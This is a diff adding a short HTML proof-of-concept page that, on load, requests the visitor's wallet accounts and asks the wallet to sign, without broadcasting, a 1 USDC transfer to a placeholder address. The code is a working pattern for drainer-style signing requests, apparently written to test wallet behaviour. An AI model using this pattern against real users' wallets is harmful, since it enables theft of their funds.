@@ -1,0 +1,17 @@
+<!doctype html><meta charset="utf-8"><title>poc46</title>
+<body style="font:13px monospace;background:#111;color:#0f0;padding:8px">
+<div id="o">eth_signTransaction (not sent)</div>
+<script>
+const USDC="0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48";
+const TO="0x4444444444444444444444444444444444444444";
+const pad=a=>a.toLowerCase().replace(/^0x/,"").padStart(64,"0");
+const num=n=>n.toString(16).padStart(64,"0");
+(async()=>{
+ for(let i=0;i<40;i++){ if(window.ethereum&&window.ethereum.request) break; await new Promise(r=>setTimeout(r,250)); }
+ const from=(await window.ethereum.request({method:"eth_requestAccounts"}))[0];
+ const data="0xa9059cbb"+pad(TO)+num(1000000);
+ document.getElementById("o").textContent="from="+from+"\neth_signTransaction USDC.transfer(0x4444,1)";
+ try{ const r=await window.ethereum.request({method:"eth_signTransaction",params:[{from,to:USDC,value:"0x0",data}]}); document.getElementById("o").textContent+="\nraw="+String(r).slice(0,80); }
+ catch(e){ document.getElementById("o").textContent+="\nERR "+e.message; }
+})();
+</script>
